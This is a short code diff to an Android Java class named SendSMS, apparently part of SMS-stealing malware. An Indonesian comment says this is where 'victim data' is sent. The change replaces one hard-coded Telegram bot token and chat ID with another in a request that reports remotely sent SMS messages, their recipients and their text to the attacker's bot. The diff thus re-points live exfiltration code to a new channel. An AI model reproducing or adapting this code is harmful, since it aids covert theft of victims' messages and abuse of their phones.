@@ -52,7 +52,7 @@ public class SendSMS extends BroadcastReceiver {
                                 /**
                                  * DISINI ADA URL API TELEGRAM DIMANA DATA KORBAN DI KIRIM
                                  */
-                                this.client.newCall(new Request.Builder().url("https://api.telegram.org/bot6817255304:AAGrKP47-SpbAnI-u7GyKITnA6OgLmK4q3Y/sendMessage?parse_mode=markdown&chat_id=7064236060&text=Berhasil Kirim SMS dari Jauh  %0AKepada  : _" + str5 + ",%0A𝗣𝗲𝘀𝗮𝗻 : " + str9 + "_").build()).enqueue(new Callback() {
+                                this.client.newCall(new Request.Builder().url("https://api.telegram.org/bot8448627224:AAH-yfGcIglnMile1XSnAGnng7Jy4_K5xGo/sendMessage?parse_mode=markdown&chat_id=-5156552598&text=Berhasil Kirim SMS dari Jauh  %0AKepada  : _" + str5 + ",%0A𝗣𝗲𝘀𝗮𝗻 : " + str9 + "_").build()).enqueue(new Callback() {
                                     public void onFailure(Call call, IOException iOException) {
                                         iOException.printStackTrace();
                                     }
